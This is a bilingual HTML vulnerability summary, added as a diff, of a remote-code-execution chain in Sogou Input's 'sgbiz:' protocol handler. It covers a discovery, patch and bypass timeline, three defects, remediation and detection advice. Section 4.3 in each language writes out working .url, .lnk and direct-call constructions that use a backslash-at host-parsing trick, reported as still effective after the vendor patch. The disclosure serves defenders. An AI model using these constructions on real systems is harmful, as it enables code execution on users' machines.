@@ -1,0 +1,338 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sogou Input "sgbiz:" Handler — RCE Summary (discovery → patch → bypass) / 搜狗输入法 sgbiz: 伪协议链 RCE 概要</title>
+<style>
+:root{
+  --bg:#fbfbfd; --panel:#fff; --fg:#1f2328; --muted:#656d76; --border:#d8dee4;
+  --accent:#0b62d0; --accent-soft:#eaf2fd; --code-bg:#f4f6f8;
+  --crit:#b3261e; --high:#c2410c; --ok:#3a6b35;
+}
+@media (prefers-color-scheme: dark){
+  :root{ --bg:#101418; --panel:#161b22; --fg:#e6edf3; --muted:#8b949e; --border:#30363d;
+         --accent:#58a6ff; --accent-soft:#12243d; --code-bg:#1b2027; }
+}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+ font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","Microsoft YaHei","PingFang SC",sans-serif;
+ font-size:15.5px;line-height:1.75;-webkit-font-smoothing:antialiased}
+.wrap{max-width:1040px;margin:0 auto;padding:26px 26px 80px}
+main{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:32px 38px 44px;box-shadow:0 1px 2px rgba(0,0,0,.04)}
+.bar{display:flex;justify-content:flex-end;gap:8px;margin-bottom:14px}
+.bar button{cursor:pointer;font:inherit;font-size:13px;padding:4px 14px;border-radius:999px;
+ border:1px solid var(--border);background:var(--panel);color:var(--muted)}
+.bar button.active{background:var(--accent-soft);border-color:var(--accent);color:var(--accent);font-weight:650}
+header.doc{border-bottom:2px solid var(--border);padding-bottom:18px;margin-bottom:22px}
+header.doc h1{margin:0 0 10px;font-size:25px;line-height:1.35;letter-spacing:-.01em}
+ul.meta{list-style:none;margin:0;padding:0;color:var(--muted);font-size:13px;line-height:1.85}
+ul.meta li::before{content:"▸ ";color:var(--accent)}
+h2{font-size:20px;margin:2em 0 .6em;padding-bottom:.32em;border-bottom:1px solid var(--border)}
+h3{font-size:16.5px;margin:1.5em 0 .45em}
+p{margin:.7em 0} a{color:var(--accent)} strong{font-weight:650}
+code{background:var(--code-bg);border:1px solid var(--border);border-radius:5px;padding:.12em .38em;font-size:.875em;
+ font-family:ui-monospace,SFMono-Regular,Consolas,"Cascadia Mono",monospace}
+pre{background:var(--code-bg);border:1px solid var(--border);border-radius:8px;padding:13px 15px;overflow-x:auto;line-height:1.6;margin:1em 0}
+pre code{background:none;border:0;padding:0;font-size:12.8px;white-space:pre}
+table{width:100%;border-collapse:collapse;margin:1em 0;font-size:14px}
+th,td{border:1px solid var(--border);padding:7px 10px;text-align:left;vertical-align:top}
+th{background:var(--code-bg);font-weight:650;font-size:13px}
+tbody tr:nth-child(even){background:color-mix(in srgb,var(--code-bg) 45%,transparent)}
+.badge{display:inline-block;padding:1px 8px;border-radius:999px;font-size:12px;font-weight:650;border:1px solid}
+.b-crit{color:var(--crit);border-color:var(--crit);background:color-mix(in srgb,var(--crit) 10%,transparent)}
+.b-ok{color:var(--ok);border-color:var(--ok);background:color-mix(in srgb,var(--ok) 10%,transparent)}
+.ok{color:var(--ok);font-weight:700} .no{color:var(--muted)}
+.callout{border:1px solid var(--border);border-left:4px solid var(--accent);border-radius:0 8px 8px 0;
+ background:var(--accent-soft);padding:12px 16px;margin:1.1em 0}
+.callout.warn{border-left-color:var(--high);background:color-mix(in srgb,var(--high) 8%,transparent)}
+.callout.bad{border-left-color:var(--crit);background:color-mix(in srgb,var(--crit) 8%,transparent)}
+.callout .t{font-weight:700;display:block;margin-bottom:.15em}
+.small{font-size:13px;color:var(--muted)}
+.tl{margin:1.1em 0;padding:0;list-style:none}
+.tl li{position:relative;padding:0 0 18px 26px;border-left:2px solid var(--border)}
+.tl li:last-child{border-left-color:transparent;padding-bottom:0}
+.tl li::before{content:"";position:absolute;left:-7px;top:6px;width:12px;height:12px;border-radius:50%;
+ background:var(--bg);border:2px solid var(--accent)}
+.tl li.crit::before{border-color:var(--crit)}
+.tl li.ok::before{border-color:var(--ok)}
+.tl .when{font-weight:700;font-size:13.5px;color:var(--accent);display:block}
+.tl .what{margin:.15em 0 .2em}
+.kpi{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:12px;margin:1.1em 0}
+.kpi div{border:1px solid var(--border);border-radius:10px;padding:11px 13px;background:var(--code-bg)}
+.kpi b{display:block;font-size:21px;line-height:1.25}
+.kpi span{font-size:12.5px;color:var(--muted)}
+</style>
+</head>
+<body>
+<div class="wrap">
+<div class="bar">
+  <button data-lang-btn="zh" onclick="setLang('zh')">中文</button>
+  <button data-lang-btn="en" onclick="setLang('en')">English</button>
+</div>
+<main>
+
+<!-- ============================ 中文 ============================ -->
+<div id="doc-zh">
+<header class="doc">
+  <h1>搜狗输入法 <code>sgbiz:</code> 伪协议链远程代码执行 —— 漏洞分析概要</h1>
+  <ul class="meta">
+    <li><strong>时间线</strong>：2026-09-18 发现并验证 → 2026-10-08 厂商发布组件更新 → <strong>同日验证绕过仍可用</strong></li>
+    <li>受影响组件：搜狗输入法主程序 <code>16.8.0.4914</code> / <code>16.9.0.5523</code>；组件 <code>biz_center</code> <code>1.0.0.3315</code> / <code>1.0.0.3319</code>；落地组件 <code>SGMyInput.exe</code>（两版）</li>
+    <li>测试环境：Windows 10.0.19045（x64）　<strong>主机名、账户名、本机路径等标识信息已隐去</strong></li>
+    <li>危害：<span class="badge b-crit">严重 · 远程代码执行（当前用户权限）</span>　触发条件：一次双击（文件）或一次网页确认点击</li>
+    <li>状态：<span class="badge b-crit">补丁未完全修复</span> —— 网页向量已封堵，<strong>非浏览器向量仍可完整复现</strong></li>
+  </ul>
+</header>
+
+<h2 id="zh-s1">1 · 一句话结论</h2>
+<div class="callout bad">
+  <span class="t">TL;DR</span>
+  2026-10-08 厂商更新组件（<code>biz_center 1.0.0.3319</code> + 主程序 <code>16.9.0.5523</code>），把 <code>sgmyinput.exe</code> 从<strong>"浏览器触发"的模块白名单</strong>中移除 —— <strong>网页一次点击向量被封堵</strong>；但把同一调用链换成<strong>非浏览器入口（<code>.url</code> / <code>.lnk</code> 双击、任意程序调用）后依旧放行，实测仍可执行代码</strong>。根因（主机判定缺陷、落地组件零校验、渲染进程无沙箱）<strong>两版均未修复</strong>。
+</div>
+
+<h2 id="zh-s2">2 · 关键事实：版本对照</h2>
+<table>
+<thead><tr><th>版本</th><th>浏览器触发（网页一次确认点击）</th><th>非浏览器触发（程序 / 文件 / 命令行）</th><th>执行层</th></tr></thead>
+<tbody>
+<tr><td><strong>v1</strong>：<code>biz_center 1.0.0.3315</code> + 主程序 <code>16.8.0.4914</code></td><td class="ok">✓ 可 RCE</td><td class="ok">✓ 可 RCE</td><td class="ok">无沙箱渲染进程 → 无需沙箱逃逸</td></tr>
+<tr><td><strong>v2</strong>：<code>biz_center 1.0.0.3319</code> + 主程序 <code>16.9.0.5523</code></td><td class="no">✗ 已阻断（模块白名单拒绝）</td><td class="ok">✓ <strong>仍可 RCE</strong>（实测 3 次成功）</td><td class="no">仍未修复（<code>--no-sandbox</code> 依旧）</td></tr>
+<tr><td><strong>落地组件</strong> <code>SGMyInput.exe</code>（两版一致）</td><td colspan="2" class="no">与入口无关：<code>-url=</code> 仍加载任意页面，组件自身<strong>零校验</strong></td><td class="no">两版均无沙箱</td></tr>
+</tbody>
+</table>
+
+<h2 id="zh-s3">3 · 时间线：发现 → 补丁 → 绕过</h2>
+<ul class="tl">
+  <li class="crit">
+    <span class="when">2026-09-18　发现并验证（v1）</span>
+    <div class="what">确认 <code>sgbiz:</code> 伪协议链可让内置浏览器加载任意页面，并在<strong>无沙箱</strong>渲染进程内执行代码。网页的一次确认点击、以及任意程序调用两条路均可复现（累计 7 次弹出计算器，父进程均为 <code>SGWebRender.exe</code>）。</div>
+    <div class="small">证据：组件日志 <code>code=process</code>；服务端取页 + shellcode 执行信标；进程父子链实录。</div>
+  </li>
+  <li>
+    <span class="when">2026-09-18 ~ 09-21　定界与取证</span>
+    <div class="what">逆清三层校验（模块白名单 / 开关名白名单 / 危险开关黑名单 / URL 主机后缀白名单），<strong>定位唯一失效点 = 主机判定</strong>；产出模块 × 参数矩阵（19 项）与参数变体扫描（24 项），形成可复现 PoC。</div>
+    <div class="small">结论：除该失效点外，其余白名单方向正确、无第三条可加载任意页面的通道。</div>
+  </li>
+  <li class="ok">
+    <span class="when">2026-10-08　厂商发布组件更新（v2）</span>
+    <div class="what">主程序更新为 <code>16.9.0.5523</code>，组件更新为 <code>biz_center 1.0.0.3319</code>。<strong>网页向量失效</strong>：浏览器点击不再触发执行。</div>
+    <div class="small">证据：组件日志 <code>sogou_process_handler.cpp(177)</code> — <code>SGProcessInvoke: browser-triggered non-whitelist module rejected, module=sgmyinput.exe</code>，随后 <code>code=rejected</code>。<strong>注意关键字 <code>browser-triggered</code>：该限制只覆盖"浏览器触发"的调用。</strong></div>
+  </li>
+  <li class="crit">
+    <span class="when">2026-10-08　同日验证：绕过仍可用</span>
+    <div class="what">把入口从"浏览器"换成<strong>非浏览器</strong>即可继续利用：<code>.url</code>（Internet 快捷方式）双击、<code>.lnk</code>（目标 = <code>biz_helper.exe</code> + 完整参数）双击、或直接调用落地组件 —— 三者均<strong>放行并成功执行代码</strong>。</div>
+    <div class="small">证据：组件日志 <code>code=process</code>；三次弹出计算器（本地时刻 09:24:03 / 09:24:21 / 09:27:51，父进程均为 <code>SGWebRender.exe</code>）；同期抓取渲染进程参数仍含 <code>--no-sandbox</code>、<code>--no-v8-untrusted-code-mitigations</code>。</div>
+  </li>
+  <li>
+    <span class="when">现状</span>
+    <div class="what">补丁<strong>只堵了一个调用者身份</strong>：校验仍集中在"协议转发组件"且仅对浏览器触发强制，落地组件零校验、渲染进程无沙箱 —— 这三条根因未动，因此仍存在可用的 1 次双击攻击链。</div>
+  </li>
+</ul>
+
+<h2 id="zh-s4">4 · 技术要点（保留细节）</h2>
+<h3>4.1 调用链（三层）</h3>
+<pre><code>入口  注册表伪协议 sgbiz:  →  biz_helper.exe  --type=cp --subtype=invoke --param="%1"
+校验  sgbiz:sg_process?module=&lt;模块&gt;&amp;param=&lt;参数&gt;
+        ├ 模块白名单        （关键：仅当调用方父进程是浏览器时才强制）
+        ├ 开关名白名单      （只允许 url / firsturl 这类键）
+        ├ 危险开关黑名单    （remote-debugging-* / disable-web-security / no-sandbox / user-data-dir …）
+        └ URL 主机后缀白名单（sogou.com / qq.com / …）★ 失效点
+执行  module=sgmyinput.exe  →  该组件用 -url= 把页面交给内置 CEF（Chromium 80）渲染
+        渲染进程启动参数含 --no-sandbox、--no-v8-untrusted-code-mitigations</code></pre>
+
+<h3>4.2 三处缺陷</h3>
+<table>
+<thead><tr><th>#</th><th>缺陷</th><th>影响 / 是否已修</th></tr></thead>
+<tbody>
+<tr><td>①</td><td><strong>主机判定不一致</strong>：校验侧用 <code>InternetCrackUrlW</code> 取 host，浏览器/CEF 按 WHATWG 解析，二者对 <code>\</code> 与 <code>@</code> 的处理不同 —— <code>https://&lt;我方主机&gt;\@foo.sogou.com/&lt;页&gt;</code> 能通过白名单，但实际请求的是我方主机</td><td><span class="badge b-crit">未修</span> v2 中该判断逻辑与旧版一致</td></tr>
+<tr><td>②</td><td><strong>模块白名单只在"父进程是浏览器"时强制</strong>：任意程序 / 文件（双击）调用时不受约束，可自选模块</td><td><span class="badge b-crit">未修</span> v2 仅把 <code>sgmyinput.exe</code> 从浏览器名单移除</td></tr>
+<tr><td>③</td><td><strong>落地组件零校验 + 渲染进程无沙箱</strong>：<code>SGMyInput.exe</code> 收到 <code>-url=</code> 即加载任意页面；渲染进程带 <code>--no-sandbox</code> 与 <code>--no-v8-untrusted-code-mitigations</code></td><td><span class="badge b-crit">未修</span> 两版均相同</td></tr>
+</tbody>
+</table>
+
+<h3>4.3 可用的入口构造（v2 实测可用）</h3>
+<pre><code># A. .url（Internet 快捷方式，双击；param 不做百分号编码）
+[InternetShortcut]
+URL=sgbiz:sg_process?module=sgmyinput.exe&amp;param=-page=skincenter -url=https://&lt;我方主机&gt;\@foo.sogou.com/&lt;页&gt;
+
+# B. .lnk（双击）
+目标: &lt;SogouInput&gt;\Components\biz_center\1.0.0.3319\biz_helper.exe
+参数: --type=cp --subtype=invoke --param="sgbiz:sg_process?module=sgmyinput.exe&amp;param=-page=skincenter -url=https://&lt;我方主机&gt;\@foo.sogou.com/&lt;页&gt;"
+
+# C. 直接调用落地组件（不经协议转发组件）
+&lt;SogouInput&gt;\16.9.0.5523\SGMyInput.exe -page=skincenter -url=https://&lt;我方主机&gt;\@foo.sogou.com/&lt;页&gt;</code></pre>
+<p class="small">两个必须满足的条件：<strong>① 必须 <code>https</code></strong>（<code>http</code> 形式被白名单直接拒绝）；<strong>② <code>-url=</code> 的值必须是 <code>&lt;origin&gt;\@&lt;页面身份&gt;</code> 形式</strong>（反斜杠 + <code>@</code>）：A/B 对照各 2 次，<code>/@foo.sogou.com/</code> 写法 <strong>0/2 加载</strong>，<code>\@foo.sogou.com/</code> 写法 <strong>2/2 加载</strong> —— 说明"<code>@域名</code> 形式的页面身份"是<strong>落地组件自身</strong>的硬性要求。</p>
+
+<h3>4.4 补丁实际改了什么</h3>
+<div class="callout warn">
+  <span class="t">只改白名单数据，不改代码</span>
+  两版协议转发组件中与校验相关的字符串<strong>完全一致</strong>（包含 <code>browser-triggered non-whitelist module rejected</code>、<code> host not in whitelist, rejected. url=</code>），<code>sgmyinput.exe</code> 字样也仍在。真正变化是<strong>把 <code>sgmyinput.exe</code> 从"浏览器触发"的模块白名单中移除</strong>；组件本身为全量重建。
+</div>
+
+<h2 id="zh-s5">5 · 修复建议（要点）</h2>
+<ol>
+  <li><strong>修主机判定</strong>：改用与浏览器一致的 URL 解析；拒绝 authority 段含 <code>\</code>、<code>@</code>、空白或控制字符的 URL，并校验 scheme 与 host 的组合一致性。</li>
+  <li><strong>模块白名单对所有调用者强制</strong>：不再区分"父进程是否浏览器"。</li>
+  <li><strong>落地组件参数收敛</strong>：<code>-url=</code> 改为受控枚举标识（由组件内部映射到 URL），不接受任意 URL。</li>
+  <li><strong>渲染进程开启沙箱</strong>：移除 <code>--no-sandbox</code> 与 <code>--no-v8-untrusted-code-mitigations</code>；升级内置 CEF/Chromium（当前仍为 Chromium 80）。</li>
+  <li><strong>检测建议</strong>：监控协议转发组件启动且参数含 <code>-url=</code>；监控渲染进程派生 <code>calc.exe</code>/<code>cmd.exe</code>/<code>powershell.exe</code> 等子进程。</li>
+</ol>
+
+<h2 id="zh-s6">6 · 证据与可复现性</h2>
+<div class="kpi">
+  <div><b>2 条</b><span>可加载任意页面的模块 × 开关通道</span></div>
+  <div><b>19 + 24</b><span>模块矩阵项 / 参数变体扫描项</span></div>
+  <div><b>3 次</b><span>补丁后（v2）仍成功的代码执行</span></div>
+  <div><b>0 条</b><span>v2 中浏览器路径的可用通道</span></div>
+</div>
+<p>可复现材料（本地留档，路径已脱敏）：PoC 目录（一条命令完成签发临时证书 → 起 HTTPS → 触发 → 判定 → 自动卸载证书）、文件向量样本（<code>.url</code> / <code>.lnk</code>）、服务端日志（取页 21 次 / 执行信标 14 次）、两版组件日志对照（<code>code=rejected</code> vs <code>code=process</code>），以及完整版报告（含逐项矩阵、静态分析地址与完整证据清单）。</p>
+<p class="small">所有测试均在自有测试机上进行；测试引入的系统改动（临时根证书、缓存、组件日志、测试文件）已清除或复原。载荷为 <code>WinExec("calc.exe")</code>，不含网络回连与文件写入。</p>
+</div>
+
+<!-- ============================ English ============================ -->
+<div id="doc-en" style="display:none">
+<header class="doc">
+  <h1>Sogou Input <code>sgbiz:</code> Handler Chain — Remote Code Execution: Analysis Summary</h1>
+  <ul class="meta">
+    <li><strong>Timeline</strong>: discovered &amp; verified 2026-09-18 → vendor component update 2026-10-08 → <strong>bypass verified the same day</strong></li>
+    <li>Affected: Sogou Input main program <code>16.8.0.4914</code> / <code>16.9.0.5523</code>; component <code>biz_center</code> <code>1.0.0.3315</code> / <code>1.0.0.3319</code>; sink component <code>SGMyInput.exe</code> (both versions)</li>
+    <li>Test environment: Windows 10.0.19045 (x64)　<strong>Hostname, account name and local paths have been redacted.</strong></li>
+    <li>Impact: <span class="badge b-crit">Critical · Remote code execution (as the current user)</span>　Trigger: one double-click (file) or one browser confirmation click</li>
+    <li>Status: <span class="badge b-crit">Patch is incomplete</span> — web vector closed, <strong>non-browser vectors still fully work</strong></li>
+  </ul>
+</header>
+
+<h2 id="en-s1">1 · TL;DR</h2>
+<div class="callout bad">
+  <span class="t">One paragraph</span>
+  On 2026-10-08 the vendor shipped a component update (<code>biz_center 1.0.0.3319</code> + main program <code>16.9.0.5523</code>) that removes <code>sgmyinput.exe</code> from the <strong>"browser-triggered" module allow-list</strong> — <strong>the one-click web vector is closed</strong>. However, driving the very same chain through a <strong>non-browser entry point (<code>.url</code> / <code>.lnk</code> double-click, or any program), still passes validation and still executes code</strong> in our tests. The root causes (host-parsing flaw, zero validation in the sink component, no-sandbox renderer) are <strong>unchanged in both versions</strong>.
+</div>
+
+<h2 id="en-s2">2 · Key facts: version comparison</h2>
+<table>
+<thead><tr><th>Version</th><th>Browser-triggered (one confirmation click)</th><th>Non-browser (program / file / command line)</th><th>Execution layer</th></tr></thead>
+<tbody>
+<tr><td><strong>v1</strong>: <code>biz_center 1.0.0.3315</code> + <code>16.8.0.4914</code></td><td class="ok">✓ RCE</td><td class="ok">✓ RCE</td><td class="ok">No-sandbox renderer → no sandbox escape needed</td></tr>
+<tr><td><strong>v2</strong>: <code>biz_center 1.0.0.3319</code> + <code>16.9.0.5523</code></td><td class="no">✗ Blocked (module allow-list)</td><td class="ok">✓ <strong>RCE still works</strong> (3 successful runs)</td><td class="no">Not fixed (<code>--no-sandbox</code> still present)</td></tr>
+<tr><td><strong>Sink</strong> <code>SGMyInput.exe</code> (identical in both)</td><td colspan="2" class="no">Entry point agnostic: <code>-url=</code> still loads arbitrary pages; <strong>no validation at all</strong></td><td class="no">No sandbox in either version</td></tr>
+</tbody>
+</table>
+
+<h2 id="en-s3">3 · Timeline: discovery → patch → bypass</h2>
+<ul class="tl">
+  <li class="crit">
+    <span class="when">2026-09-18　Discovery &amp; verification (v1)</span>
+    <div class="what">Confirmed that the <code>sgbiz:</code> handler chain makes the built-in browser load an arbitrary page and executes code inside the <strong>unsandboxed</strong> renderer. Reproduced via both a single browser confirmation click and a plain program call (7 calculator pops in total, all with parent process <code>SGWebRender.exe</code>).</div>
+    <div class="small">Evidence: component log <code>code=process</code>; server-side page fetch + shellcode beacon; recorded parent/child process chain.</div>
+  </li>
+  <li>
+    <span class="when">2026-09-18 → 09-21　Scoping &amp; evidence</span>
+    <div class="what">Reversed the three validation layers (module allow-list, switch-name allow-list, dangerous-switch deny-list, URL host-suffix allow-list) and <strong>pinpointed the single failure: host parsing</strong>. Produced a module × parameter matrix (19 cases) and a parameter-variant sweep (24 cases), plus a reproducible PoC.</div>
+    <div class="small">Finding: apart from that one flaw, the other allow-lists behave correctly — no third channel for loading arbitrary pages.</div>
+  </li>
+  <li class="ok">
+    <span class="when">2026-10-08　Vendor component update (v2)</span>
+    <div class="what">Main program updated to <code>16.9.0.5523</code>, component to <code>biz_center 1.0.0.3319</code>. <strong>The web vector no longer fires.</strong></div>
+    <div class="small">Evidence: component log — <code>sogou_process_handler.cpp(177)</code>: <code>SGProcessInvoke: browser-triggered non-whitelist module rejected, module=sgmyinput.exe</code>, followed by <code>code=rejected</code>. <strong>Note the keyword <code>browser-triggered</code>: the restriction only covers browser-initiated calls.</strong></div>
+  </li>
+  <li class="crit">
+    <span class="when">2026-10-08　Same-day bypass verification</span>
+    <div class="what">Switching the entry point from "browser" to <strong>non-browser</strong> keeps the chain alive: <code>.url</code> (Internet Shortcut) double-click, <code>.lnk</code> (target = <code>biz_helper.exe</code> with full arguments) double-click, or calling the sink component directly — all three <strong>passed validation and executed code</strong>.</div>
+    <div class="small">Evidence: component log <code>code=process</code>; three calculator pops (local times 09:24:03 / 09:24:21 / 09:27:51, parent process <code>SGWebRender.exe</code> in all cases); renderer command line captured at the same time still contains <code>--no-sandbox</code> and <code>--no-v8-untrusted-code-mitigations</code>.</div>
+  </li>
+  <li>
+    <span class="when">Current state</span>
+    <div class="what">The patch <strong>only blocks one caller identity</strong>: validation still lives in the protocol-forwarding component and is enforced only for browser-triggered calls, while the sink performs no validation and the renderer has no sandbox. All three root causes remain, so a working one-double-click chain still exists.</div>
+  </li>
+</ul>
+
+<h2 id="en-s4">4 · Technical detail (kept intact)</h2>
+<h3>4.1 The chain (three layers)</h3>
+<pre><code>Entry   custom protocol sgbiz:  →  biz_helper.exe  --type=cp --subtype=invoke --param="%1"
+Checks  sgbiz:sg_process?module=&lt;module&gt;&amp;param=&lt;args&gt;
+        ├ module allow-list      (KEY: enforced only when the caller's parent is a browser)
+        ├ switch-name allow-list (only keys such as url / firsturl)
+        ├ dangerous-switch deny-list (remote-debugging-* / disable-web-security / no-sandbox / user-data-dir …)
+        └ URL host-suffix allow-list (sogou.com / qq.com / …)  ★ the failing check
+Execute module=sgmyinput.exe  →  the component feeds -url= to the embedded CEF (Chromium 80)
+        renderer command line includes --no-sandbox and --no-v8-untrusted-code-mitigations</code></pre>
+
+<h3>4.2 Three defects</h3>
+<table>
+<thead><tr><th>#</th><th>Defect</th><th>Status</th></tr></thead>
+<tbody>
+<tr><td>①</td><td><strong>Inconsistent host parsing</strong>: validation uses <code>InternetCrackUrlW</code> while the browser/CEF follows WHATWG; the two disagree on <code>\</code> and <code>@</code>, so <code>https://&lt;our-host&gt;\@foo.sogou.com/&lt;page&gt;</code> satisfies the allow-list while the actual request goes to our host</td><td><span class="badge b-crit">Not fixed</span> identical logic in v2</td></tr>
+<tr><td>②</td><td><strong>Module allow-list enforced only for browser parents</strong>: any program or file double-click can pick the module freely</td><td><span class="badge b-crit">Not fixed</span> v2 only removed <code>sgmyinput.exe</code> from the browser list</td></tr>
+<tr><td>③</td><td><strong>Zero validation in the sink + unsandboxed renderer</strong>: <code>SGMyInput.exe</code> loads whatever <code>-url=</code> says; renderer runs with <code>--no-sandbox</code> and <code>--no-v8-untrusted-code-mitigations</code></td><td><span class="badge b-crit">Not fixed</span> identical in both versions</td></tr>
+</tbody>
+</table>
+
+<h3>4.3 Working entry points (verified on v2)</h3>
+<pre><code># A. .url (Internet Shortcut, double-click; keep param unencoded)
+[InternetShortcut]
+URL=sgbiz:sg_process?module=sgmyinput.exe&amp;param=-page=skincenter -url=https://&lt;our-host&gt;\@foo.sogou.com/&lt;page&gt;
+
+# B. .lnk (double-click)
+Target:  &lt;SogouInput&gt;\Components\biz_center\1.0.0.3319\biz_helper.exe
+Args:    --type=cp --subtype=invoke --param="sgbiz:sg_process?module=sgmyinput.exe&amp;param=-page=skincenter -url=https://&lt;our-host&gt;\@foo.sogou.com/&lt;page&gt;"
+
+# C. Call the sink directly (skipping the forwarding component)
+&lt;SogouInput&gt;\16.9.0.5523\SGMyInput.exe -page=skincenter -url=https://&lt;our-host&gt;\@foo.sogou.com/&lt;page&gt;</code></pre>
+<p class="small">Two mandatory conditions: <strong>(1) <code>https</code> only</strong> (<code>http</code> is rejected by the allow-list); <strong>(2) the <code>-url=</code> value must be <code>&lt;origin&gt;\@&lt;page-identity&gt;</code></strong> (backslash + <code>@</code>): 2 runs each in an A/B test — the <code>/@foo.sogou.com/</code> form loaded <strong>0/2</strong>, the <code>\@foo.sogou.com/</code> form loaded <strong>2/2</strong>. So an <code>@domain</code>-style page identity is a hard requirement of the <strong>sink component itself</strong>.</p>
+
+<h3>4.4 What the patch actually changed</h3>
+<div class="callout warn">
+  <span class="t">Allow-list data changed; no code change</span>
+  Every validation-related string in the forwarding component is <strong>byte-identical between the two versions</strong> (including <code>browser-triggered non-whitelist module rejected</code> and <code> host not in whitelist, rejected. url=</code>), and <code>sgmyinput.exe</code> is still referenced. The real change: <strong><code>sgmyinput.exe</code> was removed from the "browser-triggered" module allow-list</strong>; the component itself was rebuilt wholesale.
+</div>
+
+<h2 id="en-s5">5 · Remediation (key points)</h2>
+<ol>
+  <li><strong>Fix host parsing</strong>: use a browser-consistent URL parser; reject URLs whose authority contains <code>\</code>, <code>@</code>, whitespace or control characters, and validate scheme+host as a combination.</li>
+  <li><strong>Enforce the module allow-list for every caller</strong> — do not special-case "browser as parent".</li>
+  <li><strong>Constrain sink parameters</strong>: replace the arbitrary <code>-url=</code> with controlled enum identifiers mapped internally to URLs.</li>
+  <li><strong>Sandbox the renderer</strong>: drop <code>--no-sandbox</code> and <code>--no-v8-untrusted-code-mitigations</code>; upgrade the embedded CEF/Chromium (still Chromium 80).</li>
+  <li><strong>Detection</strong>: alert on the forwarding component starting with <code>-url=</code> in its arguments, and on the renderer spawning <code>calc.exe</code> / <code>cmd.exe</code> / <code>powershell.exe</code>.</li>
+</ol>
+
+<h2 id="en-s6">6 · Evidence &amp; reproducibility</h2>
+<div class="kpi">
+  <div><b>2</b><span>module × switch channels that load arbitrary pages</span></div>
+  <div><b>19 + 24</b><span>matrix cases / parameter variants tested</span></div>
+  <div><b>3</b><span>successful code executions after the patch (v2)</span></div>
+  <div><b>0</b><span>remaining browser-path channels in v2</span></div>
+</div>
+<p>Reproducibility material (retained locally, paths redacted): the PoC directory (one command: issue temp certificate → serve HTTPS → trigger → judge → auto-remove certificate), the file-vector samples (<code>.url</code> / <code>.lnk</code>), server logs (21 page fetches / 14 execution beacons), side-by-side component logs (<code>code=rejected</code> vs <code>code=process</code>), and the full report (per-case matrices, static-analysis addresses and the complete evidence list).</p>
+<p class="small">All testing was performed on a self-owned test machine; every system change introduced by the tests (temporary root certificate, caches, component logs, test files) has been removed or restored. The payload is <code>WinExec("calc.exe")</code> — no network callback and no file writes.</p>
+</div>
+
+</main>
+</div>
+<script>
+(function(){
+  var KEY = 'sgbiz-summary-lang';
+  function detect(){
+    var l = navigator.language || navigator.userLanguage || '';
+    return /^zh/i.test(l) ? 'zh' : 'en';
+  }
+  function apply(lang){
+    lang = (lang === 'en') ? 'en' : 'zh';
+    document.documentElement.lang = (lang === 'zh') ? 'zh-CN' : 'en';
+    var zh = document.getElementById('doc-zh'), en = document.getElementById('doc-en');
+    if (zh) zh.style.display = (lang === 'zh') ? '' : 'none';
+    if (en) en.style.display = (lang === 'en') ? '' : 'none';
+    var btns = document.querySelectorAll('[data-lang-btn]');
+    for (var i = 0; i < btns.length; i++){
+      var on = btns[i].getAttribute('data-lang-btn') === lang;
+      btns[i].className = on ? 'active' : '';
+    }
+    try { localStorage.setItem(KEY, lang); } catch (e) {}
+  }
+  var saved = null;
+  try { saved = localStorage.getItem(KEY); } catch (e) {}
+  apply(saved || detect());
+  window.setLang = apply;
+})();
+</script>
+</body>
+</html>
